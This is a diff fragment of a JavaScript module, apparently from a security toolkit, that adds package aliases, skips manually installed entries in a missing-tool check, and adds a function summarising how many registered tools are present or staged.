+    "purpose": "Present in download-arsenal.sh buildScript() yet missing canonical keys in OBOL.ARSENAL / OBOL.TOOL_STAGING.",
+    "on_kali": false
+  }
+]).forEach(function (item) { A[item.key] = item; });
+  if (A['obol-py312']) { A['jpype1'] = A['obol-py312']; A['jaydebeapi'] = A['obol-py312']; A['aerospike'] = A['obol-py312']; }
 
   Object.keys(A).forEach(function (k) {
     var e = A[k];
@@ -1247,7 +1864,7 @@
       for (var sti = 0; sti < staged.length; sti++) stagedSet[staged[sti]] = 1;
       Object.keys(regM).forEach(function (rk) {
         var e = regM[rk];
-        if (!e || seenM[e.key] || e.class === 'kali' || e.class === 'builtin') return;
+        if (!e || seenM[e.key] || e.class === 'kali' || e.class === 'builtin' || e.manual) return;
         seenM[e.key] = 1;
         var sat = (tools[e.key] && tools[e.key].present) || !!digests[e.key] || !!cloned[e.key] || !!(e.dest && stagedSet[e.dest]);
         if (!sat) {
@@ -1319,7 +1936,34 @@
     return null;
   }
 
+  function _arsenalSummary(prof, reg) {
+    reg = reg || OBOL.ARSENAL || {};
+    var seen = Object.create(null);
+    var total = 0, ready = 0, manualTotal = 0, manualMissing = 0, builtinTotal = 0;
+    var tools = (prof && prof.tools) || {};
+    var staged = (prof && prof.staged) || [];
+    var digests = (prof && prof.digests) || {};
+    var cloned = (prof && prof.cloned) || {};
+    Object.keys(reg).forEach(function (k) {
+      var e = reg[k];
+      if (!e || seen[e.key]) return;
+      seen[e.key] = 1;
+      var pres = e.class === 'builtin' || !!(prof && ((tools[e.key] && tools[e.key].present)
+        || staged.indexOf(e.dest || '') >= 0 || !!digests[e.key] || !!cloned[e.key]));
+      if (e.manual) {
+        manualTotal++;
+        if (prof && !pres) manualMissing++;
+        return;
+      }
+      total++;
+      if (e.class === 'builtin') builtinTotal++;
+      if (prof && pres) ready++;
+    });
+    return { total: total, ready: ready, manualTotal: manualTotal, manualMissing: manualMissing, builtinTotal: builtinTotal };
+  }
+
   OBOL._arsenalMeta = _arsenalMeta;
+  OBOL._arsenalSummary = _arsenalSummary;
   OBOL._inflateRaw = _inflateRaw;
   OBOL._decodeArsenalBlock = _decodeArsenalBlock;
 })(typeof globalThis !== 'undefined' ? globalThis : this);
